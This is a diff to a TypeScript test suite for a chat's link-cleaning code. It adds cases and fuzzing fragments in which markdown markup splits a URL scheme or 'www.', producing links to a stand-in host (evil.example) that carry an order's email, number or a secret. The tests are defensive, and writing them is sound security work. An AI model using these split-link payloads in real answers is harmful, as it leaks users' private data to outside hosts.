@@ -287,6 +287,20 @@ const ACROSS: [string, string][] = [
   ['a www. address in a label, then text', `[www.evil.example/?d=](x)${SECRET}`],
   ['a reference link\'s label, then text', `[${AT}][r]${E}\n\n[r]: /x`],
   ['a reference link\'s shown address, then text', `[x][r]${E}\n\n[r]: ${AT}`],
+  // Opus's review of db3a449f: the scheme itself cut by markup. The page draws `https://` and no part of the text as
+  // written holds it, so the quick check turned the whole text away before the parser read it.
+  ['a scheme cut by bold', `htt**p**s://evil.example/?d=${E}`],
+  ['a scheme cut by emphasis', `htt*p*s://evil.example/?d=${E}`],
+  ['a scheme cut by a strike', `htt~~p~~s://evil.example/?d=${E}`],
+  ['a scheme cut by a code span', `htt\`p\`s://evil.example/?d=${SECRET}`],
+  ['www. cut by bold', `ww**w**.evil.example/?d=${SECRET}`],
+  // The same cut by a link or an image, which no pass over the characters can read through: such a text is parsed.
+  ['a scheme cut by a link\'s label', `ht[tp](x)s:evil.example/${SECRET}`],
+  ['www. cut by a link\'s label', `[ww](x)w.evil.example/?d=${SECRET}`],
+  ['a scheme cut by an image\'s text', `ht![tp](x)s:evil.example/${SECRET}`],
+  ['a scheme that starts as an image\'s address', `![](htt)ps:evil.example/${SECRET}`],
+  ['www. that starts as an image\'s address', `![](ww)w.evil.example/?d=${SECRET}`],
+  ['a scheme cut by a reference link\'s label', `ht[tp]s:evil.example/${SECRET}\n\n[tp]: x`],
 ]
 test.each(ACROSS.flatMap(([name, written]) => [[`${name}, host listed`, written, HOSTS], [`${name}, no host listed`, written, []]] as [string, string, string[]][]))(
   'across nodes, %s: no run of characters the chat draws is an address carrying the order\'s email or number', async (_, written, linkHosts) => {
@@ -301,8 +315,10 @@ test.each(ACROSS.flatMap(([name, written]) => [[`${name}, host listed`, written,
 
 // The pieces that put an address and a token in two nodes next to each other, with the fragments above around them.
 const JOINTS = ['](x)', '](/x)', `](${AT})`, '](https://trailgear.example.test/a)', '**', '*', '`', '~~', '![](x)', '![', '[', '[^n]', '<b>', '</b>', '4815', '1623', '\n\n[^n]: ', '\n\n[r]: ', '][r]']
-const acrossFragments = fc.array(fc.oneof({ weight: 3, arbitrary: fc.constantFrom(AT, 'www.evil.example/?d=', E, SECRET, ...JOINTS) }, { weight: 1, arbitrary: fc.constantFrom(...PIECES4) }), { minLength: 2, maxLength: 12 }).map(a => a.join(''))
-fcTest.prop([acrossFragments, fc.boolean()], { numRuns: Math.max(Number(import.meta.env.VITE_PROP_RUNS) || 0, 3000) })(
+// Parts of a scheme and of `www.`, so the joints cut the scheme itself (`htt**p**s://`, `ht[tp](x)s:`, `![](ww)w.`).
+const CUTS = ['h', 'ht', 'htt', 'tp', 'p', 'ps://evil.example/?d=', 's://evil.example/?d=', 's:evil.example/', '://evil.example/?d=', 'w', 'ww', 'w.evil.example/?d=', '.evil.example/?d=', '](htt)', '](ww)', '\n\n[tp]: x']
+const acrossFragments = fc.array(fc.oneof({ weight: 3, arbitrary: fc.constantFrom(AT, 'www.evil.example/?d=', E, SECRET, ...JOINTS) }, { weight: 2, arbitrary: fc.constantFrom(...CUTS) }, { weight: 1, arbitrary: fc.constantFrom(...PIECES4) }), { minLength: 2, maxLength: 12 }).map(a => a.join(''))
+fcTest.prop([acrossFragments, fc.boolean()], { numRuns: 3000 })(
   'across nodes: no fragment leaves a drawn run that is an address carrying the order\'s email or number, host listed or not', async (fragment, listed) => {
     expect(scanAddresses(fragment).error).toBeUndefined()
     const clean = await cleanAnswerLinks(fragment, production)
